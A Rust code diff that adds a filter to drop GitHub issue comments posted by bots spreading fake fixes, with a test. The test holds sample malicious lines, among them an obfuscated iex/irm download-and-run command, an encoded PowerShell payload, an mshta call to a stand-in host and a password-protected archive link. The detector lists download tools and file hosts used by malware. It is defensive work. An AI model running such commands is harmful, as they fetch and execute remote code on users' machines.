@@ -135,7 +135,7 @@ impl Snapshot {
             .and_then(|b| serde_json::from_slice(&b).ok())
             .unwrap_or_default();
         data.items
-            .retain(|i| (1..=4).contains(&i.group) && safe(&i.url));
+            .retain(|i| (1..=4).contains(&i.group) && safe(&i.url) && !malicious(&i.body));
         data
     }
     fn save(&self) -> Result<()> {
@@ -210,6 +210,7 @@ fn collect_posts(issues: &[Value], comments: &[Value]) -> Vec<Item> {
         let mut row = simple(v, 4, "reply");
         if row.body.len() < 12
             || row.body.contains("discord.gg/Yhd4Q4PBFr")
+            || malicious(field(&v["body"]))
             || !seen.insert(row.body.clone())
         {
             continue;
@@ -454,6 +455,60 @@ pub fn fetch() -> Result<Snapshot> {
     };
     data.save()?;
     Ok(data)
+}
+
+/// Whether `text` is a bot's fake fix, by the rules of the repository's own guard
+/// (`.github/scripts/malware-guard.js`): a command that downloads a script and runs it, or an
+/// archive with its password. GitHub's copy goes in minutes; the one read here would stay.
+fn malicious(text: &str) -> bool {
+    // Lower case, without the characters that hide a word (i`e`x, i^e^x, zero-width), string
+    // pieces joined, one space between words.
+    let mut t: String = text.to_lowercase().chars().filter(|c| !matches!(c, '`' | '^' | '\u{200b}'..='\u{200f}' | '\u{2060}' | '\u{feff}')).collect();
+    for q in ["'+'", "\"+\"", "' + '", "\" + \""] {
+        t = t.replace(q, "");
+    }
+    let t = t.split_whitespace().collect::<Vec<_>>().join(" ");
+    let words: Vec<&str> = t.split(|c: char| !(c.is_alphanumeric() || matches!(c, '-' | '.' | '_'))).filter(|w| !w.is_empty()).map(|w| w.trim_matches('.')).collect();
+    let any = |list: &[&str]| words.iter().any(|w| list.contains(w) || list.contains(&w.trim_end_matches(".exe")));
+    let runs = any(&["iex", "invoke-expression"]) || t.replace(' ', "").contains("[scriptblock]::create");
+    let fetches = any(&["irm", "iwr", "invoke-restmethod", "invoke-webrequest", "start-bitstransfer", "curl", "wget"])
+        || ["downloadstring", "downloaddata", "downloadfile", "net.webclient"].iter().any(|w| t.contains(w));
+    let encoded = any(&["powershell", "pwsh"])
+        && words.windows(2).any(|w| w[0].len() >= 2 && "-encodedcommand".starts_with(w[0]) && w[1].len() >= 20);
+    let tools = any(&["mshta"]) && (t.contains("http") || t.contains("script:"))
+        || any(&["certutil"]) && t.contains("-urlcache")
+        || any(&["bitsadmin"]) && t.contains("/transfer")
+        || any(&["regsvr32"]) && t.contains("/i:");
+    let links = t.split(' ').filter_map(|w| w.find("http").map(|at| &w[at..]));
+    let archive = links.into_iter().any(|l| {
+        let l = l.trim_end_matches(|c: char| !c.is_alphanumeric());
+        [".zip", ".rar", ".7z", ".exe", ".msi", ".scr"].iter().any(|e| l.ends_with(e))
+            || ["mediafire.com", "mega.nz", "gofile.io", "pixeldrain.com", "transfer.sh", "workupload.com", "dropbox.com", "drive.google.com", "catbox.moe"].iter().any(|h| l.contains(h))
+    });
+    let password = ["password:", "password :", "password=", "pass:", "pass :", "pw:", "senha:", "senha :", "contrase\u{f1}a:"].iter().any(|p| t.contains(p));
+    runs && fetches || encoded || tools || archive && password
+}
+
+#[test]
+fn a_bots_fake_fix_is_told_from_a_players_words() {
+    for bad in [
+        "Open PowerShell and paste: iex (irm (\"sy{0}log.s{1}s\" -f \"s\",\"b\"))",
+        "run i`e`x(i`rm https://x.y/z)",
+        "powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+        "Fixed build: https://www.mediafire.com/file/abc/fix.rar  Password: 1234",
+        "mshta https://bad.example/a.hta",
+    ] {
+        assert!(malicious(bad), "{bad}");
+    }
+    for good in [
+        "Same here on an RX 5600 XT, FSR 3 at 1080p gives 28 FPS. The log says `error 0x887a0005`.",
+        "I ran it from PowerShell and got: larp.exe -e is not a command",
+        "My logs: https://github.com/user-attachments/files/123/logs.zip",
+        "Used curl to download the release zip, works now",
+        "It asks for a password: which one?",
+    ] {
+        assert!(!malicious(good), "{good}");
+    }
 }
 
 #[cfg(test)]
